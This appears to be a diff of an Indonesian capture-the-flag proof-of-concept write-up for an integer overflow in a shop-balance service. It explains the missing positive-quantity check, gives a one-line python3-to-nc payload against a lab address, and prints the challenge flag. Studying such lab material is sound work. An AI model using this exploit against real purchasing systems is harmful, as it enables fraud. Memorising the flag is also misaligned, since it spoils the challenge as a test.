@@ -1,12 +1,16 @@
 === POC PWN-02 : Integer Overflow (Shop Balance) ===
 
+[KENAPA TEKNIK INI]
 Program menghitung total = qty * 1000000 dalam signed 32-bit integer tanpa
-validasi qty > 0. Mengirim qty negatif (misal -1) atau angka besar yang wrap
-menjadi negatif membuat total <= saldo (1000), sehingga pembelian berhasil.
+mengecek apakah qty > 0. Mengirim angka negatif (-1) atau angka besar yang
+wrap-around membuat total <= saldo (1000) sehingga pembelian lolos.
 
->>> PAYLOAD / COMMAND <<<
-# Pilih menu 2 di nc <IP> 8086, lalu kirim -1 (atau 4295 untuk 32-bit wrap):
+[ARTI COMMAND / PAYLOAD]
+- '2\n' : Pilih menu 2 (PWN-02)
+- '-1'  : Jumlah negatif membuat total = -1000000 <= 1000 (saldo malah bertambah)
+
+[COMMAND / PAYLOAD]
 python3 -c "print('2\n-1\n0')" | nc 192.168.56.1 8086
 
->>> FLAG <<<
+[FLAG]
 LKS{integer_overflow_beli_flag}
